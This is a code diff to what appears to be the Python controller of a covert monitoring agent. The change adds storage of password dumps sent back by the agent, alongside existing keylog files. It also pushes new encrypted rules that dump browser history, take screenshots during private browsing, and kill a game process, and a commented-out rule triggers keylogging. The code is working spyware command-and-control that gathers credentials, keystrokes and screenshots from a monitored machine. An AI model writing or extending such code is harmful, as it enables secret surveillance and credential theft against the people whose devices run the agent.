@@ -154,7 +154,7 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     for z in range(3):
                         print("Size mismatch, requesting resend...")
                         conn.send(ConvertToClientReadableMessage(encrypt(b"INVALID<|:|>"+ f"{id}".encode(), symmetricKey)).decode().encode('utf-8'))
-                        data = conn.recv(10240)
+                        data = conn.recv(102400)
                         output = data.decode()
                         output = decrypt(ConvertToReadableMessage(str(output)).encode(), symmetricKey).decode('utf-8')
                         print(output)
@@ -172,7 +172,7 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                             # Process chunks until we've received all the data
                             while total_decrypted < int(size):
                                 # Receive more data
-                                data = conn.recv(10240)
+                                data = conn.recv(102400)
                                 if not data:
                                     break
                                 buffer += data
@@ -301,6 +301,19 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                         os.mkdir(os.path.join(current_dir, "KeyLogs", date))
                     with open(os.path.join(current_dir, "KeyLogs", date, outputt.WindowTitle + ".txt"), "a") as keylog:
                         keylog.write(outputt.Log)
+                
+                elif Protobuftype == "PasswordDumpOutput":
+                    outputt = Serialize_pb2.PasswordDumpOutput()
+                    outputt.ParseFromString(outputb)
+                    print(outputt.PasswordDumpString)
+                    date = datetime.today().strftime('%Y-%m-%d')
+                    if not os.path.exists(os.path.join(current_dir, "PasswordDumps")):
+                        os.mkdir(os.path.join(current_dir, "PasswordDumps"))
+                    if not os.path.exists(os.path.join(current_dir, "PasswordDumps", date)):
+                        os.mkdir(os.path.join(current_dir, "PasswordDumps", date))
+                    with open(os.path.join(current_dir, "PasswordDumps", date, "Dump.txt"), "w") as passwordlog:
+                        passwordlog.write(outputt.PasswordDumpString)
+                    
                     
 
 def CommandTheAgent(conn, symmetricKey):
@@ -406,9 +419,10 @@ def main(oldKey):
                                     if msg1 == b'rules?':
                                         print("rules?") # Writing the rules
                                         conn.send(ConvertToClientReadableMessage(encrypt(b'yes', symmetricKey)).decode().encode('utf-8'))
-                                        link = base62.encodebytes(b'http://example.com/rules.xml')
+                                        link = base62.encodebytes(b'minecraft.net')
                                         # + b'"' + link.encode('utf-8') + b'"'
-                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.StartKeyLog()}</if><if>[Browser.CurrentSite() != "BpvTv9A46Pl6Ent"]{System.StopKeyLog()}</if><if>[Browser.IsPrivateMode()]{System.StartKeyLog()}</if><if>[!Browser.IsPrivateMode()]{System.StopKeyLog()}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><once>Browser.HistoryDump()</once><if>[Browser.IsPrivateMode()]{<every>[5]{System.ScreenShotDesktop()}</every>}</if><if>[System.IsProcessRunning(steam)]{System.ShowMessage(No more Playing!); System.KillProcess(steam)}</if><if>[Browser.CurrentSite() == "2vpklZMd2e6dNM17XY"]{Special.SendMessage(Your son is a blocker)}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        #conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.StartKeyLog()}</if><if>[Browser.CurrentSite() != "BpvTv9A46Pl6Ent"]{System.StopKeyLog()}</if><if>[Browser.IsPrivateMode()]{System.StartKeyLog()}</if><if>[!Browser.IsPrivateMode()]{System.StopKeyLog()}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                         # conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.ScreenShotDesktop()}</if><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                         #conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                     CommandTheAgent(conn, symmetricKey)
